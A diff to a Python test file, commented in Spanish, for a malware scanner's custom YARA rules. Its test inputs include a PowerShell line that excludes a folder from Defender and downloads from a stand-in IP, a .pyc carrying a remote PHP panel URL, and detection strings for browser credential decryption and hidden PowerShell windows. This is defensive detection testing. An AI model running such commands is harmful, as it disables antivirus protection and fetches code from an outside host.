@@ -93,6 +93,16 @@ for regla, cadenas in (("remany_java_powershell_oculto", b" -WindowStyle Hidden 
                        ("remany_java_roba_navegador", b" PK11SDR_Decrypt ")):
     assert [m.identifier for m in estatico.cargar_reglas_propias().scan(CABEZA + cadenas).matching_rules] == [regla], regla
 assert not estatico.cargar_reglas_propias().scan(CABEZA + b" https://www.youtube.com/watch?v=dQw4w9WgXcQ retrieveWebhookById discord.com/api/webhooks ").matching_rules
+
+# 2026-11-26: un script que excluye una carpeta de Defender y baja algo; un .pyc con una página PHP en una IP (no en una local). Inofensivos: solo texto
+propias = lambda datos: [m.identifier for m in estatico.cargar_reglas_propias().scan(datos).matching_rules]  # noqa: E731
+assert propias(b"Add-MpPreference -ExclusionPath $env:APPDATA\r\n$r = irm http://203.0.113.9/a") == ["remany_powershell_excluye_defender"]
+assert propias(b"Add-MpPreference -ExclusionPath C:\\proyectos\\build") == []  # la exclusión sola (un script de desarrollo), sin bajar nada, no
+PYC = b"\xcb\r\r\n" + bytes(12)  # la cabecera de un .pyc: el número mágico y «\r\n»
+assert propias(PYC + b"\xfa\x24http://203.0.113.9:4531/aer.php") == ["remany_pyc_panel_por_ip"]
+assert propias(PYC + b"\xfa\x24http://127.0.0.1:8000/index.php") == [] and propias(b"http://203.0.113.9:4531/aer.php") == []  # local, o no es un .pyc: no
+libreria = comprimido([("lib/servicio.pyc", PYC + b"http://203.0.113.9:4531/aer.php")])  # y dentro de un zip (estatico.de_dentro mira los .pyc)
+assert any(r == "remany_pyc_panel_por_ip" and "dentro: lib/servicio.pyc" in d for r, d in estatico.yara(libreria) or []), estatico.yara(libreria)
 estatico.cargar_reglas = cargar_reglas
 
 # Las reglas de verdad (las que baja «remany actualiza») compilan y notepad.exe no da coincidencias
